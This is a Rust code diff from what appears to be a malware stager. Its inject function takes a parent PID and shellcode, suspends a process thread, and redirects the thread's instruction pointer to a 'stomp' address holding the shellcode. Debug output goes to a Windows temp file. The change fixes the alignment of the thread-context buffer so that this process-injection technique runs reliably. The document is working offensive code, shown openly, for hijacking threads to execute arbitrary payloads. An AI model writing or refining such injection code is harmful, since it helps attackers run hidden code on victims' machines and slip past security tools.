@@ -411,12 +411,18 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         // Suspend the main thread so we can safely modify its context.
         fn_suspend(pi.hThread.0 as *mut c_void);
 
-        let mut ctx = vec![0u8; CONTEXT_SIZE];
+        // x64 CONTEXT must be 16-byte aligned. Vec<u8> is 1-byte aligned, so
+        // GetThreadContext silently corrupts data if the pointer isn't aligned.
+        // Over-allocate by 15 bytes and manually align up to the next 16B boundary.
+        let mut ctx_raw = vec![0u8; CONTEXT_SIZE + 15];
+        let ctx_aligned = (ctx_raw.as_mut_ptr() as usize + 15) & !15usize;
+        let ctx = ctx_aligned as *mut u8;
+
         // ContextFlags is at offset 48 (after P1Home..P6Home = 6×8 bytes)
-        let flags_ptr = ctx.as_mut_ptr().add(FLAGS_OFFSET) as *mut u32;
+        let flags_ptr = ctx.add(FLAGS_OFFSET) as *mut u32;
         *flags_ptr = CONTEXT_FULL;
 
-        let gtc_ok = fn_get_ctx(pi.hThread.0 as *mut c_void, ctx.as_mut_ptr());
+        let gtc_ok = fn_get_ctx(pi.hThread.0 as *mut c_void, ctx);
 
         let existing = std::fs::read_to_string("C:\\Windows\\Temp\\stager_dbg.txt").unwrap_or_default();
         if gtc_ok == 0 {
@@ -424,11 +430,11 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
             let _ = std::fs::write("C:\\Windows\\Temp\\stager_dbg.txt", msg.as_bytes());
         } else {
             // Redirect RIP to our shellcode
-            let rip_ptr = ctx.as_mut_ptr().add(RIP_OFFSET) as *mut u64;
+            let rip_ptr = ctx.add(RIP_OFFSET) as *mut u64;
             *rip_ptr = stomp_addr as u64;
             *flags_ptr = CONTEXT_FULL;
 
-            let stc_ok = fn_set_ctx(pi.hThread.0 as *mut c_void, ctx.as_ptr());
+            let stc_ok = fn_set_ctx(pi.hThread.0 as *mut c_void, ctx);
             let msg = std::format!("{}SetThreadContext: {} RIP→0x{:X}\n",
                 existing, if stc_ok != 0 { "ok" } else { "FAILED" }, stomp_addr as u64);
             let _ = std::fs::write("C:\\Windows\\Temp\\stager_dbg.txt", msg.as_bytes());
